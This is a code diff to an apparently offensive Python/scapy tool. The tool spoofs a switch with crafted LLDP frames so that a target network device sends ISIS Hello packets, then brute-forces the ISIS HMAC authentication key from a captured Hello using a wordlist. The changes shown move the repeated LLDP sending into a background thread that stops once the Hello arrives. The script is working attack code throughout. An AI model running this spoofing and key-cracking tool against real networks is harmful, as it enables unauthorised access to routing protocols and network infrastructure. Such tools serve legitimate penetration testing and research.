@@ -99,8 +99,12 @@ def derive_ip(input: bytes) -> bytes:
 def derive_autosense(input: bytes) -> bytes:
     return input[:3] + os.urandom(6) + input[-10:]
 
-# Derive received LLDP packet and send it back
-def send_lldp(packet: Packet, iface):
+# Derive received LLDP packet and send it back.
+# The crafted frame is sent repeatedly (~1s apart, up to `count` times) to keep
+# the target emitting ISIS Hellos, but stops immediately once stop_event is set
+# (i.e. as soon as the ISIS Hello is captured). Runs in a background thread so
+# the sniff loop stays free to receive that Hello.
+def send_lldp(packet: Packet, iface, stop_event=None, log=print, count=10):
     src_mac = packet[0].getlayer(LLDPDUChassisID).id
     src_ip = packet[0].getlayer(LLDPDUManagementAddress).management_address
     src_fa = packet[0].getlayer(LLDPDUGenericOrganisationSpecific, 1)
@@ -162,7 +166,17 @@ def send_lldp(packet: Packet, iface):
     #pkt_to_send.show()
     # TODO : Check packet conformity before sending ?
     #wrpcap(filename="Wireshark_captures/output_lldp.pcapng",pkt=pkt_to_send)
-    sendp(pkt_to_send, iface=iface, count=10, inter=1)
+
+    # Send one frame at a time so we can stop between sends as soon as the ISIS
+    # Hello is received. verbose=False suppresses scapy's "Sent N packets" line.
+    for i in range(count):
+        if stop_event is not None and stop_event.is_set():
+            break
+        sendp(pkt_to_send, iface=iface, verbose=False)
+        log(f"Sent LLDP packet ({i + 1}/{count}).")
+        # Wait ~1s before the next send, but break early if the Hello arrives.
+        if stop_event is not None and stop_event.wait(1):
+            break
 
 # Compute Ko, First-Hash and Second-Hash.
 # hashmod/hash_len select the algorithm: sha256/HASH_LEN for RFC 5310 HMAC-SHA256,
@@ -246,7 +260,6 @@ def main():
     # On the first LLDP from the target, impersonate a switch and send a LLDP packet to trigger the ISIS Hello;
     # On the ISIS Hello from the target, dissect the packet and find the key.
     # Forming ISIS adjacency from virtual VOSS switch is outside the scope of this script for now...
-    start_time = time.time()
     state = {}
 
     if len(sys.argv) != 3:
@@ -274,18 +287,28 @@ def main():
         with print_lock:
             print("\r\033[K" + msg, flush=True)  # \r + clear-to-EOL wipes the counter line
 
+    # Set as soon as the ISIS Hello is captured, to stop the LLDP sender early.
+    stop_sending = threading.Event()
+
     def handle(pkt):
         # LLDP from the target -> impersonate a switch to trigger the ISIS Hello.
         # Keep received state in state to only trigger the send_lldp() once
         if pkt.haslayer(LLDPDU) and not state.get("lldp_sent"):
             log("Received LLDP packet.")
             state["lldp_sent"] = True
-            send_lldp(pkt, iface)
-            log("Sent LLDP packet.")
+            # Send LLDP in the background so the sniff loop stays free to catch
+            # the ISIS Hello; the sender stops as soon as stop_sending is set.
+            state["sender"] = threading.Thread(
+                target=send_lldp,
+                args=(pkt, iface, stop_sending, log),
+                daemon=True,
+            )
+            state["sender"].start()
         # ISIS Hello back from the target
         elif pkt.haslayer(ISIS_CommonHdr):
             log("Received ISIS Hello packet.")
             state["isis"] = pkt
+            stop_sending.set()  # stop sending LLDP immediately
 
     LISTEN_TIMEOUT = 30  # seconds; Maximum LLDP timer
 
@@ -297,7 +320,7 @@ def main():
             if stop_countdown.is_set():
                 break
             with print_lock:
-                print(f"\r\033[KListening for LLDP/ISIS Hello... {remaining:2d}s remaining",
+                print(f"\r\033[KListening for LLDP/ISIS Hello packets... {remaining:2d}s remaining",
                       end="", flush=True)
             stop_countdown.wait(1)
         with print_lock:
@@ -316,9 +339,13 @@ def main():
         timeout=LISTEN_TIMEOUT,  # timeout if no LLDP/ISIS Hello is received in time
     )
 
-    # sniff() returned (ISIS caught or timeout): stop the countdown display.
+    # sniff() returned (ISIS caught or timeout): stop the countdown and the
+    # LLDP sender if it is still running (e.g. on timeout with no ISIS Hello).
     stop_countdown.set()
     countdown_thread.join()
+    stop_sending.set()
+    if state.get("sender") is not None:
+        state["sender"].join()
 
     if "isis" not in state:
         print("No ISIS Hello captured within timeout.")
@@ -355,7 +382,6 @@ def main():
     else:
         print(f"Key not found, try another dictionnary. Authentication used is {scheme}")
 
-    print("--- %s seconds ---" % (time.time() - start_time))
 
 if __name__ == "__main__":
     main()
